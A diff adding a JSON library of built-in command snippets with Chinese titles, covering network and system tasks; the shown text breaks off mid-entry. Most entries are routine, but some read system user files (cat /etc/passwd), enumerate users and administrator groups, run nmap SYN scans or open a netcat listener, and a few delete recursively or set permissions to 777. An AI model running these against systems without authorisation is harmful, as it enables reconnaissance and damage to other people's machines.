@@ -1,0 +1,4106 @@
+{
+  "version": 1,
+  "items": [
+    {
+      "id": "snip-cf0a4c1171a4",
+      "category": "网络通信",
+      "title": "DNS 查询",
+      "command": "nslookup www.baidu.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0d481f94957b",
+      "category": "网络通信",
+      "title": "DNS 查询（Linux）",
+      "command": "dig www.baidu.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-5ba5d900b9bf",
+      "category": "网络通信",
+      "title": "SYN 扫描指定 IP",
+      "command": "nmap -sS 192.168.1.1",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0589c2bbe3ae",
+      "category": "网络通信",
+      "title": "下载资源（Linux）",
+      "command": "wget http://example.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6df497146afc",
+      "category": "网络通信",
+      "title": "使用 Netcat 测试端口连接",
+      "command": "nc -vz 192.168.1.1 80",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-d80ab698376d",
+      "category": "网络通信",
+      "title": "发送 HTTP 请求",
+      "command": "curl http://example.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-27c4b4c02248",
+      "category": "网络通信",
+      "title": "发送 POST 请求",
+      "command": "curl -X POST http://example.com/login -d 'username=user&password=pass'",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-1c061b81d670",
+      "category": "网络通信",
+      "title": "发送带自定义头部的 HTTP 请求",
+      "command": "curl -H 'User-Agent: Mozilla/5.0' http://example.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-52d080a3ee9e",
+      "category": "网络通信",
+      "title": "启动 netcat 监听指定端口",
+      "command": "netcat -l -p 12345",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7a9f43aed440",
+      "category": "网络通信",
+      "title": "启用网络接口（Linux）",
+      "command": "ifup eth0",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-126dd33065ac",
+      "category": "网络通信",
+      "title": "启用网络接口（Linux）",
+      "command": "ip link set eth0 up",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0a23b847d5df",
+      "category": "网络通信",
+      "title": "抓包分析（Linux）",
+      "command": "tcpdump -i any port 80",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ab2f6c35c810",
+      "category": "网络通信",
+      "title": "查看主机 IP 地址（Linux）",
+      "command": "hostname -I",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-c5acbc9c5309",
+      "category": "网络通信",
+      "title": "查看所有连接和监听端口",
+      "command": "netstat -ano",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-be3f89b1a2ca",
+      "category": "网络通信",
+      "title": "查看本地 ARP 缓存",
+      "command": "arp -a",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-94dd6aebe640",
+      "category": "网络通信",
+      "title": "查看本地网络配置（Linux）",
+      "command": "ifconfig",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-aca37934440e",
+      "category": "网络通信",
+      "title": "查看本地网络配置（Windows）",
+      "command": "ipconfig",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-fc75b9155338",
+      "category": "网络通信",
+      "title": "查看监听端口（Linux）",
+      "command": "ss -tulnp",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-09289637ba5f",
+      "category": "网络通信",
+      "title": "查看监听端口（Linux）",
+      "command": "netstat -tuln",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-b66225d006a1",
+      "category": "网络通信",
+      "title": "查看网络接口信息（Linux）",
+      "command": "ip a",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-fd85e40c8385",
+      "category": "网络通信",
+      "title": "查看网络接口配置（Windows）",
+      "command": "netsh interface ip show config",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-40cfc7fe9687",
+      "category": "网络通信",
+      "title": "查看网络设备状态（Linux）",
+      "command": "nmcli device status",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f23e1eebc56f",
+      "category": "网络通信",
+      "title": "查看路由信息（Linux）",
+      "command": "ip route show",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-be93ae8781c7",
+      "category": "网络通信",
+      "title": "查看路由表（Linux）",
+      "command": "route -n",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-9f0fdb7868ad",
+      "category": "网络通信",
+      "title": "查看路由表（Windows）",
+      "command": "route print",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-bead54ddc676",
+      "category": "网络通信",
+      "title": "测试端口连通性",
+      "command": "telnet 192.168.1.1 80",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-3203ad32e8a7",
+      "category": "网络通信",
+      "title": "禁用网络接口（Linux）",
+      "command": "ifdown eth0",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-4f43321f5f3a",
+      "category": "网络通信",
+      "title": "禁用网络接口（Linux）",
+      "command": "ip link set eth0 down",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-566af6fce469",
+      "category": "网络通信",
+      "title": "端口扫描",
+      "command": "nmap -p 80 192.168.1.1",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-57ce9addd32b",
+      "category": "网络通信",
+      "title": "网络性能诊断（Linux）",
+      "command": "mtr www.baidu.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-3c018ee10ac0",
+      "category": "网络通信",
+      "title": "远程文件同步（Linux）",
+      "command": "rsync -avz source/ destination/",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6dba91dd8cd9",
+      "category": "网络通信",
+      "title": "远程登录 SSH",
+      "command": "ssh user@192.168.1.1",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-599ae10a2fb2",
+      "category": "网络通信",
+      "title": "追踪路径（Linux）",
+      "command": "traceroute www.baidu.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-cf4289b7a06e",
+      "category": "网络通信",
+      "title": "追踪路径（Windows）",
+      "command": "tracert www.baidu.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-608a80f77fb8",
+      "category": "网络通信",
+      "title": "重启网络服务（Linux）",
+      "command": "service network restart",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7e0db88735c7",
+      "category": "网络通信",
+      "title": "限速下载文件（Linux）",
+      "command": "wget --limit-rate=200k http://example.com/largefile.zip",
+      "note": "",
+      "tags": [
+        "网络",
+        "通信"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-00c841fec054",
+      "category": "系统命令",
+      "title": "修改权限（Linux）",
+      "command": "chmod 777 test.sh",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-175420b1ac28",
+      "category": "系统命令",
+      "title": "列出最近登录用户（Linux）",
+      "command": "last",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-e34cee488106",
+      "category": "系统命令",
+      "title": "列出用户信息（Windows）",
+      "command": "wmic useraccount list",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-bd8a3d460699",
+      "category": "系统命令",
+      "title": "列出目录内容（Linux）",
+      "command": "ls -al",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-654c8bc28dbf",
+      "category": "系统命令",
+      "title": "列出目录内容（Windows）",
+      "command": "dir",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-33f3dd46ba54",
+      "category": "系统命令",
+      "title": "创建空文件（Linux）",
+      "command": "touch test.txt",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-63d646aa6b41",
+      "category": "系统命令",
+      "title": "创建空文件（Windows）",
+      "command": "type nul > test.txt",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-98197b620a3d",
+      "category": "系统命令",
+      "title": "删除文件（Linux）",
+      "command": "rm -f test.txt",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-baca0ad085ae",
+      "category": "系统命令",
+      "title": "删除文件（Windows）",
+      "command": "del test.txt",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f62675a29857",
+      "category": "系统命令",
+      "title": "删除目录（Linux）",
+      "command": "rm -rf test",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ad8be159cd38",
+      "category": "系统命令",
+      "title": "删除空目录（Windows）",
+      "command": "rmdir test",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-08d8a31dd893",
+      "category": "系统命令",
+      "title": "复制文件（Linux）",
+      "command": "cp 1.txt 2.txt",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-04b89a163b41",
+      "category": "系统命令",
+      "title": "复制文件（Windows）",
+      "command": "copy 1.txt 2.txt",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-4dd208635ea6",
+      "category": "系统命令",
+      "title": "当前登录用户（Linux）",
+      "command": "echo $USER",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f1abf4c520d6",
+      "category": "系统命令",
+      "title": "当前登录用户（Windows）",
+      "command": "echo %username%",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-120a3973abc5",
+      "category": "系统命令",
+      "title": "新建目录（Linux）",
+      "command": "mkdir test",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-10bce43696ad",
+      "category": "系统命令",
+      "title": "新建目录（Windows）",
+      "command": "md test",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6e334919b222",
+      "category": "系统命令",
+      "title": "查找 root 用户（Linux）",
+      "command": "grep root /etc/passwd",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-e090e3e35496",
+      "category": "系统命令",
+      "title": "查看主机名",
+      "command": "hostname",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-efd292330111",
+      "category": "系统命令",
+      "title": "查看当前用户",
+      "command": "whoami",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7efd9d93caf3",
+      "category": "系统命令",
+      "title": "查看或更改当前目录",
+      "command": "cd",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ef18205ae8e9",
+      "category": "系统命令",
+      "title": "查看本地用户（Windows）",
+      "command": "net user",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0d6d22ad4948",
+      "category": "系统命令",
+      "title": "查看本机 MAC 地址（Windows）",
+      "command": "getmac",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-33f5e2be6a51",
+      "category": "系统命令",
+      "title": "查看环境变量（Linux）",
+      "command": "env",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6dacd3235952",
+      "category": "系统命令",
+      "title": "查看环境变量（Windows）",
+      "command": "set",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-493707c5ec1f",
+      "category": "系统命令",
+      "title": "查看用户和组信息（Linux）",
+      "command": "id",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-a99ef6c90b01",
+      "category": "系统命令",
+      "title": "查看用户权限组（Windows）",
+      "command": "whoami /groups",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ddee71d4f11f",
+      "category": "系统命令",
+      "title": "查看磁盘使用情况（Linux）",
+      "command": "df -h",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-5544a86a040d",
+      "category": "系统命令",
+      "title": "查看端口使用情况",
+      "command": "netstat -ano",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-742d07b6803f",
+      "category": "系统命令",
+      "title": "查看管理员组（Windows）",
+      "command": "net localgroup administrators",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-59c6d5ea6f1b",
+      "category": "系统命令",
+      "title": "查看系统信息（Windows）",
+      "command": "systeminfo",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-54449922c47d",
+      "category": "系统命令",
+      "title": "查看系统版本（Linux）",
+      "command": "uname -a",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-c9fa89df2a04",
+      "category": "系统命令",
+      "title": "查看系统用户（Linux）",
+      "command": "cat /etc/passwd",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-c2753c449fe3",
+      "category": "系统命令",
+      "title": "查看网络接口信息（Linux）",
+      "command": "ip a",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-30babcfdee20",
+      "category": "系统命令",
+      "title": "查看网络配置（Linux）",
+      "command": "ifconfig",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-3f5d06c8128e",
+      "category": "系统命令",
+      "title": "查看网络配置（Windows）",
+      "command": "ipconfig",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-b0e13572dca8",
+      "category": "系统命令",
+      "title": "查看计划任务（Linux）",
+      "command": "crontab -l",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-e192aa154637",
+      "category": "系统命令",
+      "title": "查看计划任务（Windows）",
+      "command": "schtasks",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-71310944b404",
+      "category": "系统命令",
+      "title": "查看路由表（Linux）",
+      "command": "route -n",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-d358271aa623",
+      "category": "系统命令",
+      "title": "查看路由表（Windows）",
+      "command": "route print",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7b3948a7d2cb",
+      "category": "系统命令",
+      "title": "查看运行的进程（Windows）",
+      "command": "tasklist",
+      "note": "",
+      "tags": [
